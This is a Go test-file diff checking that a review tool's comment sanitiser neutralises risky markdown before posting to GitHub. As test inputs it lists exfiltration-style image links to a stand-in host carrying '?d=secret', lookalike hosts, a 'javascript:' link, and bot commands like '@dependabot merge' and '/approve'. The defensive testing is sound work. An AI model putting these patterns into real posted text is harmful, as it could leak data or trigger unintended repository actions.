@@ -185,3 +185,87 @@ func TestEscapeProseHTMLSeparatesTouchingTags(t *testing.T) {
 		t.Fatalf("got %q", got)
 	}
 }
+
+func TestEscapeProseHTMLNeutralisesWhatGitHubWouldActOn(t *testing.T) {
+	t.Setenv("BASE_URL", "https://prism.example")
+	cases := []struct{ name, in, want string }{
+		{"markdown image", "see ![chart](https://evil.example/x.png?d=secret) here", "see `![chart](https://evil.example/x.png?d=secret)` here"},
+		{"markdown image on github", "![x](https://github.com/a.png)", "`![x](https://github.com/a.png)`"},
+		{"reference image", "a ![x][ref] b", "a `![x][ref]` b"},
+		{"html image", `a <img src="https://evil.example/p.png"> b`, "a `<img src=\"https://evil.example/p.png\">` b"},
+		{"html image left open", "a <img\nsrc=\"https://evil.example/p.png\">", "a `<img`\nsrc=\"https://evil.example/p.png\">"},
+		{"external link", "read [the docs](https://evil.example/login) now", "read the docs (`https://evil.example/login`) now"},
+		{"external link with title", `[x](https://evil.example "t")`, "x (`https://evil.example \"t\"`)"},
+		{"github link", "see [a.go](https://github.com/acme/example/blob/main/a.go#L3)", "see [a.go](https://github.com/acme/example/blob/main/a.go#L3)"},
+		{"relative link", "see [a.go](a.go#L3) and [b](/acme/example/pull/2)", "see [a.go](a.go#L3) and [b](/acme/example/pull/2)"},
+		{"server link", "[report](https://prism.example/r/1)", "[report](https://prism.example/r/1)"},
+		{"lookalike host", "[x](https://github.com.evil.example/)", "x (`https://github.com.evil.example/`)"},
+		{"userinfo host", "[x](https://github.com@evil.example/)", "x (`https://github.com@evil.example/`)"},
+		{"protocol relative", "[x](//evil.example/a)", "x (`//evil.example/a`)"},
+		{"backslash relative", `[x](/\evil.example/a)`, "x (`/\\evil.example/a`)"},
+		{"javascript", "[x](javascript:alert(1))", "x (`javascript:alert(1`))"},
+		{"mention in link text", "[@alice](https://github.com/alice)", "[`@alice`](https://github.com/alice)"},
+		{"link text from the line above", "point](https://evil.example/a) here", "point]`(https://evil.example/a)` here"},
+		{"reference definition", "[ref]: https://evil.example/x.png", "\\[ref]: `https://evil.example/x.png`"},
+		{"github reference definition", "[ref]: https://github.com/acme", "[ref]: https://github.com/acme"},
+		{"autolink stays", "see <https://example.com/docs>", "see <https://example.com/docs>"},
+		{"bare url stays whole", "see https://example.com/a?u=@bob&x=1 too", "see https://example.com/a?u=@bob&x=1 too"},
+		{"user mention", "ask @alice about it", "ask `@alice` about it"},
+		{"team mention", "cc @acme/security-team.", "cc `@acme/security-team`."},
+		{"mention opens the line", "@alice see above", "`@alice` see above"},
+		{"bot command", "@dependabot merge", "`@dependabot` merge"},
+		{"email is not a mention", "mail ops@example.com", "mail ops@example.com"},
+		{"module version is not a mention", "golang.org/x/net@v0.1.0 and @@ -1,2 +1,3 @@", "golang.org/x/net@v0.1.0 and @@ -1,2 +1,3 @@"},
+		{"slash command", "/approve\n", "`/approve`\n"},
+		{"indented slash command", "  /merge now", "  `/merge` now"},
+		{"slash mid line", "the path /usr/bin stays", "the path /usr/bin stays"},
+		{"inline code untouched", "`![x](https://evil.example/a.png) @alice` then @bob", "`![x](https://evil.example/a.png) @alice` then `@bob`"},
+		{"stray backtick", "a ` and @bob", "a &#96; and `@bob`"},
+	}
+	for _, c := range cases {
+		if got := EscapeProseHTML(c.in); got != c.want {
+			t.Errorf("%s: got %q, want %q", c.name, got, c.want)
+		}
+	}
+}
+
+func TestEscapeProseHTMLLeavesFencesAndIndentedCodeAlone(t *testing.T) {
+	body := "![x](https://evil.example/a.png) @alice [d](https://evil.example)\n/approve\n<img src=\"https://evil.example\">\n"
+	for name, in := range map[string]string{
+		"backtick fence":   "```go\n" + body + "```\n",
+		"tilde fence":      "~~~\n" + body + "~~~\n",
+		"suggestion fence": "```suggestion\n" + body + "```\n",
+		"indented block":   "\n    ![x](https://evil.example/a.png) @alice\n    /approve\n",
+	} {
+		if got := EscapeProseHTML(in); got != in {
+			t.Errorf("%s: got %q", name, got)
+		}
+	}
+}
+
+func TestEscapeProseHTMLNeutralisingHonoursTheHygieneKillSwitch(t *testing.T) {
+	t.Setenv(RenderHygieneEnv, "off")
+	in := "![x](https://evil.example/a.png) @alice\n/approve"
+	if got := EscapeProseHTML(in); got != in {
+		t.Fatalf("got %q", got)
+	}
+}
+
+func TestInlineCommentNeutralisesProseAndKeepsTheSuggestion(t *testing.T) {
+	f := contractFinding("medium", "a.go", 3, "The guard is skipped, ping @alice and see ![x](https://evil.example/p.png).\n\n```suggestion\nif x == nil { // @alice ![y](https://evil.example/q.png)\n```\n", nil)
+	out := renderInline(f, "", "", "", "", false, false)
+	if !strings.Contains(out, "ping `@alice`") || strings.Contains(out, " ![x](") {
+		t.Fatalf("prose was posted as is:\n%s", out)
+	}
+	if !strings.Contains(out, "```suggestion\nif x == nil { // @alice ![y](https://evil.example/q.png)\n```") {
+		t.Fatalf("suggestion changed:\n%s", out)
+	}
+}
+
+func TestReplyTextIsNeutralised(t *testing.T) {
+	d, _ := renderDecision(ReplyDecision{Decision: DecisionHold, Reply: "The guard on line 12 still runs after the write, so @alice should see ![x](https://evil.example/p.png) a.go:12.", Cited: holdCite},
+		AuthorReply{Body: "This is fine."}, ThreadComment{Body: "The guard runs after the write."}, "", false)
+	if !strings.Contains(d.Reply, "`@alice`") || strings.Contains(d.Reply, " ![x](") {
+		t.Fatalf("reply = %q", d.Reply)
+	}
+}
